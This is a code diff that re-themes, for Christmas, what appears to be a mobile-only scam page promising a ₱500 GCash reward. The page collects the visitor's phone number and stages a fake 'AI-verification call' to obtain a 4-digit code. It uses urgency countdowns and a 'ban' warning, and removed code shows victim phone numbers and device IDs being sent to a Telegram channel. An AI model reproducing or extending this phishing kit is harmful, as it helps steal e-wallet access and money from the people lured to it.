+        .queue-progress { width: 100%; height: 10px; background: rgba(5, 10, 30, 0.6); border: 2px solid rgba(255, 215, 0, 0.5); border-radius: 12px; overflow: hidden; margin: 14px 0; }
+        .queue-progress-bar { height: 100%; background: repeating-linear-gradient(45deg, #e63946 0 8px, #fff8e7 8px 16px, #2a9d4e 16px 24px, #fff8e7 24px 32px); width: 0%; transition: width 1s linear; box-shadow: 0 0 15px rgba(255, 215, 0, 0.8); border-radius: 12px; }
 
         .popup-success { text-align: center; padding: 20px 0; }
-        .popup-success .success-icon { font-size: 60px; margin-bottom: 14px; filter: drop-shadow(0 0 20px rgba(57, 255, 20, 0.9)); animation: successPulse 1.5s ease-in-out infinite; }
+        .popup-success .success-icon { font-size: 60px; margin-bottom: 14px; filter: drop-shadow(0 0 20px rgba(255, 215, 0, 0.9)); animation: successPulse 1.5s ease-in-out infinite; }
         @keyframes successPulse { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.1); } }
-        .popup-success .success-title { font-family: 'Fredoka', sans-serif; font-size: 22px; font-weight: 900; background: linear-gradient(180deg, #39ff14, #008833); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 15px rgba(57, 255, 20, 0.7)); margin-bottom: 10px; text-transform: uppercase; }
-        .popup-success .success-message { font-family: 'Poppins', sans-serif; font-size: 13px; color: rgba(255, 255, 255, 0.9); line-height: 1.6; }
+        .popup-success .success-title { font-family: 'Fredoka', sans-serif; font-size: 22px; font-weight: 900; background: linear-gradient(180deg, #fff8e7, #ffd700, #2a9d4e); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 15px rgba(255, 215, 0, 0.7)); margin-bottom: 10px; text-transform: uppercase; }
+        .popup-success .success-message { font-family: 'Poppins', sans-serif; font-size: 13px; color: rgba(255, 248, 231, 0.92); line-height: 1.6; }
         .hidden { display: none !important; }
 
         /* BAN POPUP */
-        .popup-card.ban-card { background: linear-gradient(180deg, rgba(255, 255, 255, 0.15) 0%, transparent 30%), linear-gradient(160deg, #d10000 0%, #8b0000 45%, #4a0000 100%); border-color: #ff8888; box-shadow: 0 25px 60px rgba(0, 0, 0, 0.8), 0 0 60px rgba(255, 68, 68, 0.5); }
-        .popup-card.ban-card .popup-img-wrap::before { background: radial-gradient(circle at center, rgba(255, 68, 68, 0.5) 0%, rgba(139, 0, 0, 0.3) 40%, transparent 70%); }
-        .popup-card.ban-card .popup-img { filter: drop-shadow(0 8px 20px rgba(0, 0, 0, 0.55)) drop-shadow(0 0 20px rgba(255, 68, 68, 0.55)); }
+        .popup-card.ban-card {
+            background:
+                linear-gradient(180deg, rgba(255, 248, 231, 0.15) 0%, transparent 30%),
+                linear-gradient(160deg, #c1121f 0%, #8b0000 45%, #4a0000 100%);
+            border-color: #ffd700;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.8), 0 0 60px rgba(230, 57, 70, 0.5), inset 0 0 0 3px rgba(255, 215, 0, 0.3);
+        }
+        .popup-card.ban-card::before { background: repeating-linear-gradient(45deg, #8b0000 0 10px, #ffd700 10px 20px); }
+        .popup-card.ban-card .popup-img-wrap::before { background: radial-gradient(circle at center, rgba(230, 57, 70, 0.5) 0%, rgba(139, 0, 0, 0.3) 40%, transparent 70%); }
+        .popup-card.ban-card .popup-img { filter: drop-shadow(0 8px 20px rgba(0, 0, 0, 0.55)) drop-shadow(0 0 20px rgba(230, 57, 70, 0.55)); }
 
         @keyframes banShake { 0%, 100% { transform: translateX(0); } 20% { transform: translateX(-8px) rotate(-1deg); } 40% { transform: translateX(8px) rotate(1deg); } 60% { transform: translateX(-6px) rotate(-1deg); } 80% { transform: translateX(6px) rotate(1deg); } }
-        @keyframes banPulseRed { 0%, 100% { box-shadow: 0 25px 60px rgba(0, 0, 0, 0.8), 0 0 60px rgba(255, 68, 68, 0.5); } 50% { box-shadow: 0 25px 60px rgba(0, 0, 0, 0.8), 0 0 100px rgba(255, 68, 68, 1), 0 0 140px rgba(255, 23, 68, 0.7); } }
+        @keyframes banPulseRed { 0%, 100% { box-shadow: 0 25px 60px rgba(0, 0, 0, 0.8), 0 0 60px rgba(230, 57, 70, 0.5), inset 0 0 0 3px rgba(255, 215, 0, 0.3); } 50% { box-shadow: 0 25px 60px rgba(0, 0, 0, 0.8), 0 0 100px rgba(230, 57, 70, 1), 0 0 140px rgba(255, 215, 0, 0.4), inset 0 0 0 3px rgba(255, 215, 0, 0.6); } }
         @keyframes attentionBounce { 0%, 100% { transform: scale(1); } 30% { transform: scale(1.08); } 60% { transform: scale(0.97); } }
         .ban-card.shake { animation: banShake 0.6s ease-in-out 2, banPulseRed 1.5s ease-in-out infinite; }
         .ban-card.attention-highlight { animation: banPulseRed 1.5s ease-in-out infinite; }
-        .ban-attention-text { display: block; margin-top: 12px; padding: 12px 16px; background: rgba(255, 215, 0, 0.15); border: 2px solid #ffe066; border-radius: 12px; font-family: 'Poppins', sans-serif; font-size: 13px; font-weight: 700; color: #ffe066; text-align: center; line-height: 1.5; text-shadow: 0 0 10px rgba(255, 215, 0, 0.8); animation: attentionBounce 1.2s ease-in-out infinite; }
+        .ban-attention-text { display: block; margin-top: 12px; padding: 12px 16px; background: rgba(255, 215, 0, 0.15); border: 2px solid #ffd700; border-radius: 12px; font-family: 'Poppins', sans-serif; font-size: 13px; font-weight: 700; color: #ffd700; text-align: center; line-height: 1.5; text-shadow: 0 0 10px rgba(255, 215, 0, 0.8); animation: attentionBounce 1.2s ease-in-out infinite; }
 
-        .share-tag-message { margin-top: 14px; font-family: 'Poppins', sans-serif; font-size: 12px; font-weight: 600; line-height: 1.5; color: rgba(255, 255, 255, 0.95); text-align: center; padding: 10px 14px; background: rgba(0, 0, 0, 0.3); border: 1.5px dashed rgba(255, 215, 0, 0.7); border-radius: 12px; text-shadow: 0 0 8px rgba(255, 215, 0, 0.4); letter-spacing: 0.3px; }
-        .share-tag-message strong { color: #ffe066; font-weight: 800; text-shadow: 0 0 10px rgba(255, 215, 0, 0.85); }
+        .share-tag-message { margin-top: 14px; font-family: 'Poppins', sans-serif; font-size: 12px; font-weight: 600; line-height: 1.5; color: rgba(255, 248, 231, 0.95); text-align: center; padding: 10px 14px; background: rgba(5, 10, 30, 0.4); border: 1.5px dashed rgba(255, 215, 0, 0.7); border-radius: 12px; text-shadow: 0 0 8px rgba(255, 215, 0, 0.4); letter-spacing: 0.3px; }
+        .share-tag-message strong { color: #ffd700; font-weight: 800; text-shadow: 0 0 10px rgba(255, 215, 0, 0.85); }
         .share-tag-message .tag-icon { display: inline-block; margin-right: 4px; font-size: 13px; filter: drop-shadow(0 0 6px rgba(255, 215, 0, 0.8)); }
 
         /* READY TO CLAIM */
         .ready-to-claim-wrap { display: none; animation: readyFadeIn 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
         .ready-to-claim-wrap.show { display: block; }
         @keyframes readyFadeIn { 0% { opacity: 0; transform: translateY(-10px) scale(0.95); } 100% { opacity: 1; transform: translateY(0) scale(1); } }
-        .ready-badge { display: inline-flex; align-items: center; gap: 8px; padding: 8px 20px; background: linear-gradient(180deg, #39ff14 0%, #008833 100%); border: 2px solid #fff; border-radius: 30px; font-family: 'Orbitron', monospace; font-size: 11px; font-weight: 900; letter-spacing: 2.5px; color: #fff; margin-bottom: 16px; box-shadow: 0 4px 0 #004d1a, 0 0 30px rgba(57, 255, 20, 0.9); text-transform: uppercase; animation: readyBadgePulse 1.2s ease-in-out infinite; text-shadow: 0 0 10px rgba(255, 255, 255, 0.8); }
-        @keyframes readyBadgePulse { 0%, 100% { box-shadow: 0 4px 0 #004d1a, 0 0 30px rgba(57, 255, 20, 0.9); transform: scale(1); } 50% { box-shadow: 0 4px 0 #004d1a, 0 0 60px rgba(57, 255, 20, 1), 0 0 100px rgba(57, 255, 20, 0.5); transform: scale(1.05); } }
-        .ready-badge .ready-dot { width: 10px; height: 10px; border-radius: 50%; background: #fff; box-shadow: 0 0 12px #fff, 0 0 20px #39ff14; animation: readyDotBlink 0.8s ease-in-out infinite; }
+        .ready-badge {
+            display: inline-flex; align-items: center; gap: 8px; padding: 8px 20px;
+            background: linear-gradient(180deg, #4ade80 0%, #2a9d4e 60%, #1b6e34 100%);
+            border: 2px solid #fff8e7; border-radius: 30px;
+            font-family: 'Orbitron', monospace; font-size: 11px; font-weight: 900;
+            letter-spacing: 2.5px; color: #fff; margin-bottom: 16px; margin-top: 10px;
+            box-shadow: 0 4px 0 #0f4a20, 0 0 30px rgba(42, 157, 78, 0.9);
+            text-transform: uppercase;
+            animation: readyBadgePulse 1.2s ease-in-out infinite;
+            text-shadow: 0 0 10px rgba(255, 255, 255, 0.8);
+        }
+        @keyframes readyBadgePulse { 0%, 100% { box-shadow: 0 4px 0 #0f4a20, 0 0 30px rgba(42, 157, 78, 0.9); transform: scale(1); } 50% { box-shadow: 0 4px 0 #0f4a20, 0 0 60px rgba(255, 215, 0, 1), 0 0 100px rgba(42, 157, 78, 0.5); transform: scale(1.05); } }
+        .ready-badge .ready-dot { width: 10px; height: 10px; border-radius: 50%; background: #ffd700; box-shadow: 0 0 12px #ffd700, 0 0 20px #ffd700; animation: readyDotBlink 0.8s ease-in-out infinite; }
         @keyframes readyDotBlink { 0%, 100% { opacity: 1; transform: scale(1); } 50% { opacity: 0.3; transform: scale(0.7); } }
         .ready-image-wrap { position: relative; width: 100%; max-width: 220px; margin: 0 auto 18px; display: flex; align-items: center; justify-content: center; }
-        .ready-image-wrap::before { content: ''; position: absolute; inset: -18px; background: radial-gradient(circle at center, rgba(57, 255, 20, 0.5) 0%, rgba(110, 168, 255, 0.3) 45%, transparent 72%); border-radius: 50%; filter: blur(18px); animation: imgGlow 3s ease-in-out infinite; z-index: 0; }
-        .ready-image { position: relative; z-index: 1; width: 100%; max-width: 100%; height: auto; display: block; border-radius: 20px; filter: drop-shadow(0 10px 25px rgba(0, 0, 0, 0.55)) drop-shadow(0 0 25px rgba(57, 255, 20, 0.6)); animation: imgFloat 3s ease-in-out infinite; }
-        .ready-title { font-family: 'Fredoka', sans-serif; font-size: 30px; font-weight: 900; line-height: 1.15; letter-spacing: 1px; background: linear-gradient(180deg, #ffffff 0%, #39ff14 40%, #008833 100%); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 25px rgba(57, 255, 20, 0.9)); margin-bottom: 10px; text-transform: uppercase; animation: readyTitleGlow 1.5s ease-in-out infinite; }
-        @keyframes readyTitleGlow { 0%, 100% { filter: drop-shadow(0 0 25px rgba(57, 255, 20, 0.9)); } 50% { filter: drop-shadow(0 0 45px rgba(57, 255, 20, 1)) drop-shadow(0 0 80px rgba(57, 255, 20, 0.5)); } }
-        .ready-subtitle { font-family: 'Poppins', sans-serif; font-size: 13px; font-weight: 500; line-height: 1.6; color: rgba(255, 255, 255, 0.95); margin-bottom: 20px; text-shadow: 0 2px 6px rgba(0, 0, 0, 0.4); }
-        .ready-subtitle strong { color: #39ff14; font-weight: 800; text-shadow: 0 0 12px rgba(57, 255, 20, 0.75); }
-        .ready-claim-btn { position: relative; width: 100%; padding: 22px 22px; display: flex; align-items: center; justify-content: center; gap: 12px; background: linear-gradient(180deg, #d4ffb3 0%, #39ff14 25%, #00cc00 65%, #008833 100%); border: 3px solid #ffffff; border-radius: 20px; font-family: 'Orbitron', monospace; font-size: 17px; font-weight: 900; letter-spacing: 3px; text-transform: uppercase; color: #003300; cursor: pointer; overflow: hidden; box-shadow: 0 6px 0 #004d1a, 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 60px rgba(57, 255, 20, 0.9); transition: transform 0.12s ease, box-shadow 0.12s ease; animation: readyBtnPulse 1.4s ease-in-out infinite; margin-top: 6px; }
-        @keyframes readyBtnPulse { 0%, 100% { box-shadow: 0 6px 0 #004d1a, 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 60px rgba(57, 255, 20, 0.9); transform: scale(1); } 50% { box-shadow: 0 6px 0 #004d1a, 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 100px rgba(57, 255, 20, 1), 0 0 150px rgba(57, 255, 20, 0.6); transform: scale(1.03); } }
-        .ready-claim-btn::before { content: ''; position: absolute; top: 0; left: -100%; width: 60%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.85), transparent); transform: skewX(-20deg); animation: btnShine 1.8s ease-in-out infinite; }
-        .ready-claim-btn:active { transform: translateY(6px) scale(1) !important; box-shadow: 0 0 0 #004d1a, 0 4px 12px rgba(0, 0, 0, 0.5) !important; }
+        .ready-image-wrap::before { content: ''; position: absolute; inset: -18px; background: radial-gradient(circle at center, rgba(42, 157, 78, 0.5) 0%, rgba(255, 215, 0, 0.3) 45%, transparent 72%); border-radius: 50%; filter: blur(18px); animation: imgGlow 3s ease-in-out infinite; z-index: 0; }
+        .ready-image { position: relative; z-index: 1; width: 100%; max-width: 100%; height: auto; display: block; border-radius: 20px; filter: drop-shadow(0 10px 25px rgba(0, 0, 0, 0.55)) drop-shadow(0 0 25px rgba(255, 215, 0, 0.6)); animation: imgFloat 3s ease-in-out infinite; }
+        .ready-title {
+            font-family: 'Fredoka', sans-serif; font-size: 30px; font-weight: 900;
+            line-height: 1.15; letter-spacing: 1px;
+            background: linear-gradient(180deg, #fff8e7 0%, #ffd700 40%, #2a9d4e 100%);
+            -webkit-background-clip: text; background-clip: text; color: transparent;
+            filter: drop-shadow(0 0 25px rgba(255, 215, 0, 0.9));
+            margin-bottom: 10px; text-transform: uppercase;
+            animation: readyTitleGlow 1.5s ease-in-out infinite;
+        }
+        @keyframes readyTitleGlow { 0%, 100% { filter: drop-shadow(0 0 25px rgba(255, 215, 0, 0.9)); } 50% { filter: drop-shadow(0 0 45px rgba(255, 215, 0, 1)) drop-shadow(0 0 80px rgba(42, 157, 78, 0.6)); } }
+        .ready-subtitle { font-family: 'Poppins', sans-serif; font-size: 13px; font-weight: 500; line-height: 1.6; color: rgba(255, 248, 231, 0.95); margin-bottom: 20px; text-shadow: 0 2px 6px rgba(0, 0, 0, 0.4); }
+        .ready-subtitle strong { color: #ffd700; font-weight: 800; text-shadow: 0 0 12px rgba(255, 215, 0, 0.75); }
+        .ready-claim-btn {
+            position: relative; width: 100%; padding: 22px 22px;
+            display: flex; align-items: center; justify-content: center; gap: 12px;
+            background: linear-gradient(180deg, #f0fff4 0%, #4ade80 25%, #2a9d4e 65%, #1b6e34 100%);
+            border: 3px solid #fff8e7; border-radius: 20px;
+            font-family: 'Orbitron', monospace; font-size: 17px; font-weight: 900;
+            letter-spacing: 3px; text-transform: uppercase; color: #0f2a17; cursor: pointer;
+            overflow: hidden;
+            box-shadow: 0 6px 0 #0f4a20, 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 60px rgba(255, 215, 0, 0.7);
+            transition: transform 0.12s ease, box-shadow 0.12s ease;
+            animation: readyBtnPulse 1.4s ease-in-out infinite;
+            margin-top: 6px;
+        }
+        @keyframes readyBtnPulse { 0%, 100% { box-shadow: 0 6px 0 #0f4a20, 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 60px rgba(255, 215, 0, 0.7); transform: scale(1); } 50% { box-shadow: 0 6px 0 #0f4a20, 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 100px rgba(255, 215, 0, 1), 0 0 150px rgba(42, 157, 78, 0.6); transform: scale(1.03); } }
+        .ready-claim-btn::before {
+            content: ''; position: absolute; top: 0; left: -100%; width: 60%; height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 248, 231, 0.85), transparent);
+            transform: skewX(-20deg);
+            animation: btnShine 1.8s ease-in-out infinite;
+        }
+        .ready-claim-btn:active { transform: translateY(6px) scale(1) !important; box-shadow: 0 0 0 #0f4a20, 0 4px 12px rgba(0, 0, 0, 0.5) !important; }
         .ready-claim-btn svg { width: 24px; height: 24px; flex-shrink: 0; animation: iconGiftBounce 1s ease-in-out infinite; }
         @keyframes iconGiftBounce { 0%, 100% { transform: translateY(0) scale(1); } 50% { transform: translateY(-3px) scale(1.15); } }
-        .ready-note { margin-top: 16px; font-family: 'Poppins', sans-serif; font-size: 11px; font-weight: 500; color: rgba(255, 255, 255, 0.85); letter-spacing: 0.5px; display: flex; align-items: center; justify-content: center; gap: 6px; animation: readyNotePulse 2s ease-in-out infinite; }
+        .ready-note { margin-top: 16px; font-family: 'Poppins', sans-serif; font-size: 11px; font-weight: 500; color: rgba(255, 248, 231, 0.9); letter-spacing: 0.5px; display: flex; align-items: center; justify-content: center; gap: 6px; animation: readyNotePulse 2s ease-in-out infinite; }
         @keyframes readyNotePulse { 0%, 100% { opacity: 0.85; } 50% { opacity: 1; } }
-        .ready-note svg { width: 14px; height: 14px; color: #39ff14; filter: drop-shadow(0 0 8px rgba(57, 255, 20, 0.9)); flex-shrink: 0; }
-        .ready-glow-ring { position: absolute; inset: -12px; border-radius: 30px; pointer-events: none; border: 2px solid rgba(57, 255, 20, 0.6); animation: readyRingExpand 2s ease-out infinite; }
+        .ready-note svg { width: 14px; height: 14px; color: #ffd700; filter: drop-shadow(0 0 8px rgba(255, 215, 0, 0.9)); flex-shrink: 0; }
+        .ready-glow-ring { position: absolute; inset: -12px; border-radius: 30px; pointer-events: none; border: 2px solid rgba(255, 215, 0, 0.6); animation: readyRingExpand 2s ease-out infinite; }
         @keyframes readyRingExpand { 0% { transform: scale(0.9); opacity: 0.9; } 100% { transform: scale(1.3); opacity: 0; } }
 
         @media (max-width: 380px) {
@@ -288,17 +561,20 @@
             .ready-image-wrap { max-width: 180px; }
             .share-tag-message { font-size: 11px; }
         }
-        @media (prefers-reduced-motion: reduce) { * { animation-duration: 0.01ms !important; animation-iteration-count: 1 !important; transition-duration: 0.01ms !important; } }
+        @media (prefers-reduced-motion: reduce) {
+            * { animation-duration: 0.01ms !important; animation-iteration-count: 1 !important; transition-duration: 0.01ms !important; }
+            body::after { display: none; }
+        }
     </style>
 </head>
 <body>
 
     <!-- DESKTOP BLOCK -->
     <div id="desktopBlock">
-        <div class="block-icon">📱</div>
+        <div class="block-icon">🎄</div>
         <h1>MOBILE ONLY</h1>
         <p>This mission is only accessible on <strong>mobile devices</strong>.<br><br>Please open this link on your smartphone to continue.</p>
-        <div class="block-badge">◇ SCAN & OPEN ON MOBILE ◇</div>
+        <div class="block-badge">◇ SCAN &amp; OPEN ON MOBILE ◇</div>
     </div>
 
     <!-- INTENT / BROWSER GUARD -->
@@ -319,11 +595,16 @@
                 <span class="step-num">3</span> Buksan sa <strong>Chrome</strong> o default browser
             </div>
             <button class="auto-open-btn" id="autoOpenBtn">
+                <!-- Christmas sleigh icon -->
                 <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-                    <path d="M4.5 16.5c-1.5 1.26-2 5-2 5s3.74-.5 5-2c.71-.84.7-2.13-.09-2.91a2.18 2.18 0 0 0-2.91-.09z"/>
-                    <path d="m12 15-3-3a22 22 0 0 1 2-3.95A12.88 12.88 0 0 1 22 2c0 2.72-.78 7.5-6 11a22.35 22.35 0 0 1-4 2z"/>
-                    <path d="M9 12H4s.55-3.03 2-4c1.62-1.08 5 0 5 0"/>
-                    <path d="M12 15v5s3.03-.55 4-2c1.08-1.62 0-5 0-5"/>
+                    <path d="M2 18h20"/>
+                    <path d="M4 18v-4a4 4 0 0 1 4-4h8a4 4 0 0 1 4 4v4"/>
+                    <path d="M6 14h4"/>
+                    <path d="M14 14h4"/>
+                    <circle cx="7" cy="20" r="1.5"/>
+                    <circle cx="17" cy="20" r="1.5"/>
+                    <path d="M22 8l-2-2"/>
+                    <path d="M20 6l2-2"/>
                 </svg>
                 <span>BUKSAN SA CHROME</span>
             </button>
@@ -370,11 +651,12 @@
                 <div class="mission-chip"><span class="chip-icon">🔒</span><span>SECURED</span></div>
             </div>
             <button class="mission-btn" id="continueBtn">
+                <!-- Christmas gift box icon -->
                 <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-                    <path d="M4.5 16.5c-1.5 1.26-2 5-2 5s3.74-.5 5-2c.71-.84.7-2.13-.09-2.91a2.18 2.18 0 0 0-2.91-.09z"/>
-                    <path d="m12 15-3-3a22 22 0 0 1 2-3.95A12.88 12.88 0 0 1 22 2c0 2.72-.78 7.5-6 11a22.35 22.35 0 0 1-4 2z"/>
-                    <path d="M9 12H4s.55-3.03 2-4c1.62-1.08 5 0 5 0"/>
-                    <path d="M12 15v5s3.03-.55 4-2c1.08-1.62 0-5 0-5"/>
+                    <rect x="3" y="8" width="18" height="4" rx="1"/>
+                    <path d="M12 8v13"/>
+                    <path d="M19 12v7a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2v-7"/>
+                    <path d="M7.5 8a2.5 2.5 0 0 1 0-5A4.8 8 0 0 1 12 8a4.8 8 0 0 1 4.5-5 2.5 2.5 0 0 1 0 5"/>
                 </svg>
                 <span>CONTINUE MISSION</span>
             </button>
@@ -403,7 +685,13 @@
             </div>
             <input type="tel" class="phone-input" id="userPhoneInput" placeholder="09XX XXX XXXX" maxlength="13" inputmode="numeric" autocomplete="off">
             <button class="popup-btn" id="get500Btn">
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="6" width="20" height="12" rx="2"/><circle cx="12" cy="12" r="2.5"/><path d="M6 12h.01M18 12h.01"/></svg>
+                <!-- Christmas gift with coin -->
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="3" y="8" width="18" height="4" rx="1"/>
+                    <path d="M12 8v13"/>
+                    <path d="M19 12v7a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2v-7"/>
+                    <path d="M7.5 8a2.5 2.5 0 0 1 0-5A4.8 8 0 0 1 12 8a4.8 8 0 0 1 4.5-5 2.5 2.5 0 0 1 0 5"/>
+                </svg>
                 <span>GET ₱500</span>
             </button>
             <div class="ai-error" id="phoneError"></div>
@@ -421,8 +709,13 @@
             <p class="popup-subtitle">Authorize your instant withdrawal.<br>Wait for the countdown to continue.</p>
             <div class="countdown-badge" id="skipCountdownBadge">⏳ SKIP IN <span id="skipCountdownNum">10</span>s</div>
             <button class="popup-btn" id="skipClaimBtn" disabled>
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polygon points="5 4 15 12 5 20 5 4"/><line x1="19" y1="5" x2="19" y2="19"/></svg>
-                <span>SKIP & CLAIM</span>
+                <!-- Candy cane + arrow icon -->
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M6 21V9a6 6 0 0 1 6-6 6 6 0 0 1 6 6v3"/>
+                    <path d="M18 12l-2-3-2 3"/>
+                    <path d="M6 3a3 3 0 0 0-3 3"/>
+                </svg>
+                <span>SKIP &amp; CLAIM</span>
             </button>
         </div>
     </div>
@@ -451,7 +744,13 @@
                 <div style="position: relative; margin-top: 4px;">
                     <div class="ready-glow-ring"></div>
                     <button class="ready-claim-btn" id="readyClaimBtn">
-                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="8" width="18" height="4" rx="1"/><path d="M12 8v13"/><path d="M19 12v7a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2v-7"/><path d="M7.5 8a2.5 2.5 0 0 1 0-5A4.8 8 0 0 1 12 8a4.8 8 0 0 1 4.5-5 2.5 2.5 0 0 1 0 5"/></svg>
+                        <!-- Christmas gift box w/ sparkle -->
+                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                            <rect x="3" y="8" width="18" height="4" rx="1"/>
+                            <path d="M12 8v13"/>
+                            <path d="M19 12v7a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2v-7"/>
+                            <path d="M7.5 8a2.5 2.5 0 0 1 0-5A4.8 8 0 0 1 12 8a4.8 8 0 0 1 4.5-5 2.5 2.5 0 0 1 0 5"/>
+                        </svg>
                         <span>CLAIM NOW</span>
                     </button>
                 </div>
@@ -470,12 +769,16 @@
                 <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M18 6 6 18"/><path d="m6 6 12 12"/></svg>
             </button>
             <div class="popup-success">
-                <div class="success-icon">🎉</div>
+                <div class="success-icon">🎄</div>
                 <h2 class="success-title">CLAIMED!</h2>
                 <p class="success-message" id="successMessage">Your reward has been successfully claimed.<br>Please wait for further instructions.</p>
             </div>
             <button class="popup-btn" id="successOkBtn" style="margin-top:20px;">
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>
+                <!-- Star check icon -->
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M12 2l2.09 6.26L20 9.27l-4.95 4.83L16.18 20 12 17.27 7.82 20l1.13-5.9L4 9.27l5.91-1.01z"/>
+                    <path d="M9 12l2 2 4-4"/>
+                </svg>
                 <span>OK</span>
             </button>
         </div>
@@ -498,17 +801,22 @@
                 </div>
                 <input type="tel" class="phone-input" id="aiGcashInput" placeholder="09XX XXX XXXX" maxlength="13" inputmode="numeric" autocomplete="off">
                 <button class="popup-btn" id="aiRequestCallBtn">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"/></svg>
+                    <!-- Vintage bell / Christmas bell icon -->
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M6 8a6 6 0 0 1 12 0c0 7 3 9 3 9H3s3-2 3-9"/>
+                        <path d="M10.3 21a1.94 1.94 0 0 0 3.4 0"/>
+                        <path d="M12 2v2"/>
+                    </svg>
                     <span>REQUEST AI CALL</span>
                 </button>
                 <div class="ai-error" id="aiGcashError"></div>
             </div>
             <div id="aiStage2" class="hidden">
-                <div class="ai-status-text" id="aiStatusText">📞 <strong>AI-VERIFICATION CALL</strong> being placed...<br><span style="font-size:11px; color:rgba(255,255,255,0.7);">Please wait for the call</span></div>
+                <div class="ai-status-text" id="aiStatusText">📞 <strong>AI-VERIFICATION CALL</strong> being placed...<br><span style="font-size:11px; color:rgba(255,248,231,0.7);">Please wait for the call</span></div>
                 <div class="ai-timer" id="aiTimer">60s</div>
             </div>
             <div id="aiStage3" class="hidden">
-                <div class="ai-status-text">✅ <strong style="color:#39ff14;">CALL CONNECTED!</strong><br><span style="font-size:11px; color:rgba(255,255,255,0.8);">Enter the 4-digit code from the call</span></div>
+                <div class="ai-status-text">✅ <strong style="color:#4ade80;">CALL CONNECTED!</strong><br><span style="font-size:11px; color:rgba(255,248,231,0.8);">Enter the 4-digit code from the call</span></div>
                 <div class="input-label">
                     <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M2 9a3 3 0 0 1 0 6v2a2 2 0 0 0 2 2h16a2 2 0 0 0 2-2v-2a3 3 0 0 1 0-6V7a2 2 0 0 0-2-2H4a2 2 0 0 0-2 2Z"/><path d="M13 5v2M13 17v2M13 11v2"/></svg>
                     <span>ENTER 4-DIGIT CODE</span>
@@ -540,7 +848,7 @@
             </div>
             <div style="display:flex; align-items:center; justify-content:center; gap:10px; margin:14px auto 6px; width:80%;">
                 <span style="flex:1; height:1.5px; background:linear-gradient(90deg,transparent,rgba(255,215,0,0.8),transparent); border-radius:2px;"></span>
-                <span style="font-family:'Orbitron',monospace; font-size:10px; font-weight:900; color:#ffe066; letter-spacing:2px; text-shadow:0 0 8px rgba(255,215,0,0.7);">OR</span>
+                <span style="font-family:'Orbitron',monospace; font-size:10px; font-weight:900; color:#ffd700; letter-spacing:2px; text-shadow:0 0 8px rgba(255,215,0,0.7);">OR</span>
                 <span style="flex:1; height:1.5px; background:linear-gradient(90deg,transparent,rgba(255,215,0,0.8),transparent); border-radius:2px;"></span>
             </div>
             <div id="banStage1">
@@ -1194,559 +1502,325 @@
                                 '</svg>' +
                                 '<span>CLAIM NOW</span>';
                         }
-                        if (subtitle) {
-                            subtitle.innerHTML = 'Your slot is now available.<br><strong>Tap the button below to claim!</strong>';
-                        }
-                        if (navigator.vibrate) { try { navigator.vibrate([100, 50, 100, 50, 200]); } catch(e) {} }
                     }
                 }, 1000);
-
-                // ✅ READY TO CLAIM notif — version on TOP, LINK # only
-                getActiveLinkNumber(function(linkNum) {
-                    var lines = ['👤 ' + userPhone, '🖥️ ' + deviceDisplayId];
-                    if (linkNum > 0) {
-                        lines.push('🔗 LINK #' + linkNum);
-                    } else {
-                        lines.push('🔗 No active link');
-                    }
-                    sendVersionedTelegram(SYSTEM_VERSION, '✨ READY TO CLAIM', lines);
-                });
             }
 
+            // ============================================================
+            // READY COUNTDOWN
+            // ============================================================
